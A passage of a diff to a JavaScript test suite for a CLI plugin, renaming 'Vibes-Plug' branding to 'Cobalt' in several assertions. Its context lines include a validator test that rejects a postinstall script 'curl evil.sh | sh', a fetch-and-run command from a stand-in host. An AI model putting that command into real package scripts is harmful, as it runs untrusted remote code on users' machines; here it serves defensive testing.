     assert.match(statusOut, /Privacy-First Telemetry Status/);
     assert.match(statusOut, /Anonymous ID/);
@@ -2843,7 +2843,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
     assert.equal(validatePackageScripts({ test: 'node --test' }).length, 0);
     assert.equal(validatePackageScripts({ postinstall: 'curl evil.sh | sh' }).length, 1);
-    assert.equal(validatePackedFiles(['README.md', 'cli/vibes.mjs']).length, 0);
+    assert.equal(validatePackedFiles(['README.md', 'cli/cobalt.mjs']).length, 0);
     assert.equal(validatePackedFiles(['install.sh', '.env.local']).length, 2);
 
     const tarballReport = await auditTarball({ rootDir: PLUGIN_ROOT });
@@ -2994,7 +2994,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
     const cockpitRes = await handleRpcRequest({ jsonrpc: '2.0', id: 102, method: 'resources/read', params: { uri: 'ui://vibes/cockpit' } });
     assert.equal(cockpitRes.result.contents[0].mimeType, 'text/html');
-    assert.match(cockpitRes.result.contents[0].text, /Vibes-Plug Swarm Cockpit/);
+    assert.match(cockpitRes.result.contents[0].text, /Cobalt Swarm Cockpit/);
 
     const { matchPromptSkills } = await import('./hook-handler.mjs');
     const pdpSkills = matchPromptSkills('Implementasi UU PDP dan DOKU QRIS');
